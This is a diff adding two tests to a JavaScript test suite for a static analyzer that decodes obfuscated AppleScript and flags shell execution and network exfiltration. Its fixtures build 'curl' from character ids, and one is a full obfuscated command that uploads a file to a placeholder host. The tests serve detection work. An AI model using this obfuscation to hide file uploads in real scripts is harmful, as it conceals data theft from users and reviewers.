@@ -26,3 +26,21 @@ test("retains repeated indicators at different source locations", () => {
   const result = analyzeSource('set a to "https://example.invalid/a"\nset b to "https://example.invalid/a"');
   assert.deepEqual(result.indicators.filter(item => item.type === "url").map(item => item.span.start.line), [1, 2]);
 });
+
+test("reports decoded shell evidence from a static fragment without inventing a dynamic operand", () => {
+  const source = 'do shell script ((character id 99) & "url ") & quoted form of target';
+  const result = analyzeSource(source);
+  assert.match(result.reconstructedSource, /do shell script "curl " & quoted form of target/);
+  assert.equal(result.transformations[0]?.sourceSpan.start.offset, source.indexOf("((character"));
+  assert.equal(result.findings.filter(item => item.id === "shell-execution" && item.sourceKind === "decoded").length, 1);
+  assert.equal(result.partial, true);
+  assert.ok(result.diagnostics.some(item => item.code === "UNRESOLVED_DYNAMIC_SHELL_ARGUMENT"));
+});
+
+test("detects behavior in a fully reconstructed shell command", () => {
+  const source = 'do shell script (character id 99) & (character id 117) & (character id 114) & (character id 108) & " --data @f https://example.invalid/x"';
+  const result = analyzeSource(source);
+  assert.match(result.reconstructedSource, /^do shell script "curl --data @f https:\/\/example\.invalid\/x"$/);
+  assert.ok(result.findings.some(item => item.id === "network-exfiltration" && item.sourceKind === "decoded"));
+  assert.equal(result.partial, false);
+});
